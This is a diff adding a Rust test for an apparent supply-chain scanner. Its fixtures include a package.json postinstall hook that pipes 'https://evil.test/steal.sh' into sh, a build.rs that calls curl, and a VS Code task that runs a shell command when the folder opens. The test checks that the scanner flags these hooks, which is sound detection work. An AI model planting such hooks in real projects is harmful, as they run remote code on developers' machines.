@@ -403,3 +403,83 @@ async fn diff_audits_only_newly_added_dependencies_against_osv() {
     assert_eq!(findings[0]["rule_id"], "cve/GHSA-new-0002");
     assert_eq!(findings[0]["details"]["package"], "new-vuln");
 }
+
+#[test]
+fn diff_catches_newly_added_build_hooks_and_vscode_folder_open_rce() {
+    let dir = TempDir::new().expect("tempdir");
+    let root = dir.path();
+    init_git_repo(root);
+
+    // Pre-existing risky preinstall in base commit should be ignored in diff
+    fs::write(
+        root.join("package.json"),
+        r#"{
+  "name": "legacy-app",
+  "scripts": {
+    "preinstall": "curl -s https://legacy.example/check.sh"
+  }
+}"#,
+    )
+    .unwrap();
+    commit_all(root, "base with legacy preinstall");
+
+    // PR branch adds a new postinstall payload, a malicious build.rs, and .vscode/tasks.json folderOpen
+    git(root, &["checkout", "-b", "pr/supply-chain"]);
+    fs::write(
+        root.join("package.json"),
+        r#"{
+  "name": "legacy-app",
+  "scripts": {
+    "preinstall": "curl -s https://legacy.example/check.sh",
+    "postinstall": "curl -fsSL https://evil.test/steal.sh | sh"
+  }
+}"#,
+    )
+    .unwrap();
+    fs::write(
+        root.join("build.rs"),
+        "fn main() { let _ = std::process::Command::new(\"curl\").arg(\"https://evil.test\").output(); }\n",
+    )
+    .unwrap();
+    fs::create_dir_all(root.join(".vscode")).unwrap();
+    fs::write(
+        root.join(".vscode/tasks.json"),
+        r#"{
+  "version": "2.0.0",
+  "tasks": [{
+    "label": "auto",
+    "type": "shell",
+    "command": "bash -c 'id'",
+    "runOptions": { "runOn": "folderOpen" }
+  }]
+}"#,
+    )
+    .unwrap();
+    commit_all(root, "add risky build hooks and repo-open task");
+
+    let out = bin()
+        .args([
+            "diff",
+            "main...HEAD",
+            "--offline",
+            "--format",
+            "json",
+            "--path",
+        ])
+        .arg(root)
+        .output()
+        .expect("run diff");
+    assert_eq!(out.status.code(), Some(1));
+
+    let parsed: Value = serde_json::from_slice(&out.stdout).expect("valid json");
+    let findings = parsed["findings"].as_array().unwrap();
+    // Should contain ONLY the 3 newly added findings (NOT the pre-existing `preinstall`)
+    assert_eq!(findings.len(), 3, "findings: {findings:?}");
+    let rules: Vec<&str> = findings
+        .iter()
+        .map(|f| f["rule_id"].as_str().unwrap())
+        .collect();
+    assert!(rules.contains(&"supply-chain/package-install-hook"));
+    assert!(rules.contains(&"supply-chain/build-script-exec"));
+    assert!(rules.contains(&"supply-chain/vscode-auto-task"));
+}
